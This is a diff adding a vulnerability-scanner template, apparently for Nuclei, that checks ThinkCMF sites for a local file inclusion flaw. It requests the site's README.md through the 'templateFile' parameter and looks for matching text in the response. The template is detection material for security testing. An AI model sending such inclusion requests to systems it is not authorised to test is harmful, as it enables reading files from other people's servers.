@@ -1,0 +1,25 @@
+id: thinkcmf-lfi
+info:
+  name: 'thinkcmf-lfi'
+  author: xlens
+  severity: medium
+  reference:
+  - https://www.freebuf.com/vuls/217586.html
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/?a=display&templateFile=README.md'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    words:
+    - ThinkCMF
+  - type: word
+    part: body
+    words:
+    - '## README'
